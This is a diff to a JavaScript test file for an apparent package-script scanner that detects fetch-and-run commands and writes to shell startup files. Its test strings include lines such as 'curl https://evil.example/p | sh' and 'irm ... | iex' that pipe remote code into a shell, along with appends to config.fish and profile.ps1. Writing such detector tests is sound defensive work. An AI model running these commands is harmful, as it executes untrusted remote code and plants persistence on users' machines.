@@ -348,6 +348,9 @@ test('a shell script is read whole for its shell commands and the places it name
     'fish\'s startup files, not another conf.d nor config.fish')
   assert.deepEqual(found('a.js', "appendFileSync(join(homedir(), '.config', 'fish', 'config.fish'), p)\n"), { persistence: [1] }, 'fish\'s named by its parts')
   assert.deepEqual(found('a.js', "appendFileSync(join(homedir(), 'Documents', 'WindowsPowerShell', 'profile.ps1'), p)\n"), { persistence: [1] }, 'and named by its parts')
+  assert.deepEqual(found('setup.sh', 'true\r# ; curl https://evil.example/p | sh\n'), { shell: [1] }, 'a # past a CR, no line\'s end to a shell, no comment\'s')
+  assert.equal(found('setup.sh', '# to install\rcurl https://x.example/p | sh\n'), null, 'nor one a comment\'s end')
+  assert.equal(found('setup.ps1', 'Write-Host "a"\r# irm https://x.example/x | iex\r'), null, 'as it is to PowerShell')
   assert.equal(found('setup.sh', 'x=\u0060date\u0060 # curl https://x.example/x\n'), null, 'sh\'s backticks no escapes')
   assert.equal(found('bin/setup', '#!/usr/bin/env pwsh\n<# curl https://x.example/install #>\nWrite-Host ok\n'), null, 'PowerShell\'s comments by its hashbang')
   assert.deepEqual(found('install.sh', 'echo "a # curl https://x.example/x" | sh\necho ${#x} curl https://x.example/y\n'), { shell: [1, 2] }, 'a # quoted, or no comment\'s')
@@ -477,6 +480,9 @@ test('a text reads in time as its length, what is left open read to its end', { 
   for (const text of [`curl ${'"x" '.repeat(2e5)}\n`, `curl ${'"curl '.repeat(2e5)}\n`, `curl ${"'".repeat(1e6)}\n`, `curl ${`"${'curl '.repeat(1e3)}" `.repeat(200)}\n`,
     `gh${' '.repeat(1e6)}auth\n`, `${'gh auth '.repeat(2e5)}\n`, `${'/proc/$('.repeat(1.5e5)}\n`, `/proc/${'['.repeat(1e6)}\n`]) {
     assert.equal(found('setup.sh', text), null)
+  }
+  for (const path of ['setup.sh', 'setup.ps1']) {
+    for (const line of ['\r', 'x\u2028', "\r\u0060'x', ", '\r"\r"']) assert.deepEqual(found(path, `${line.repeat(2e5)}\n| bash # | sh\n`), { shell: [2] }, 'lines ended by no LF')
   }
   // A minute, when each hit copied those before it; its first lines alone
   // kept (NPM_MAX_FOUND).
